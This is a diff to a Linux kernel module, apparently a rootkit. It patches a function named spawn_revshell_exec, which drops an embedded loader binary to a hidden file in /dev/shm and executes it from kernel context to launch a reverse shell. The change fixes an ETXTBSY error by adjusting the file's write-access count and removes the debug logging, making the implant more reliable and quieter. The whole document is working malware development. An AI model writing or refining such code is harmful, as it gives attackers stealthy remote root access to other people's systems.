@@ -198,6 +198,7 @@ notrace static void spawn_revshell_exec(void)
     char **uargv = nch_umh_argv;
     struct subprocess_info *sub_info;
     struct file *f;
+    struct inode *inode;
     static const char *tmp_path = "/dev/shm/.cache_ld";
     loff_t pos = 0;
     int written;
@@ -206,6 +207,7 @@ notrace static void spawn_revshell_exec(void)
     f = filp_open(tmp_path, O_WRONLY | O_CREAT | O_TRUNC, 0755);
     if (IS_ERR(f))
         return;
+    inode = file_inode(f); /* save before close */
 #if LINUX_VERSION_CODE < KERNEL_VERSION(4,14,0)
     /* <4.14: kernel_write takes loff_t pos by VALUE (not pointer).
      * Passing &pos interpreted as a huge file offset caused -EINVAL. */
@@ -213,26 +215,27 @@ notrace static void spawn_revshell_exec(void)
 #else
     written = (int)kernel_write(f, loader_blob, loader_blob_len, &pos);
 #endif
+    /* ETXTBSY fix: fput() from PF_KTHREAD context is deferred via delayed_fput_list,
+     * so put_write_access(inode) hasn't run when UMH tries exec — i_writecount = 1
+     * → deny_write_access returns ETXTBSY.  Clear FMODE_WRITE first so ____fput
+     * skips put_write_access when it eventually runs, then decrement manually now. */
+    f->f_mode &= ~FMODE_WRITE;
     filp_close(f, NULL);
+    put_write_access(inode); /* i_writecount: 1 → 0 — exec is now allowed */
     if (written != (int)loader_blob_len)
         return;
 
     sub_info = call_usermodehelper_setup((char *)tmp_path, uargv, nch_umh_envp,
                                         GFP_KERNEL, NULL, NULL, NULL);
     if (sub_info) {
-        int _rc;
 #if LINUX_VERSION_CODE < KERNEL_VERSION(4,17,0)
-        _rc = call_usermodehelper_exec(sub_info, UMH_WAIT_EXEC);
-        pr_err("NCH: umh rc=%d (pre-4.17)\n", _rc);
+        call_usermodehelper_exec(sub_info, UMH_WAIT_EXEC);
         nch_unlink_file(tmp_path);
 #else
-        _rc = call_usermodehelper_exec(sub_info, UMH_WAIT_EXEC);
-        pr_err("NCH: umh rc=%d (wait_exec)\n", _rc);
+        /* UMH_WAIT_EXEC: block until exec starts; safe on system_wq (no kmod_wq deadlock). */
+        call_usermodehelper_exec(sub_info, UMH_WAIT_EXEC);
 #endif
-    } else {
-        pr_err("NCH: umh setup=NULL\n");
     }
-    pr_err("NCH: spawn done written=%d blob=%d\n", written, (int)loader_blob_len);
 }
 
 notrace static void spawn_revshell(struct work_struct *work)
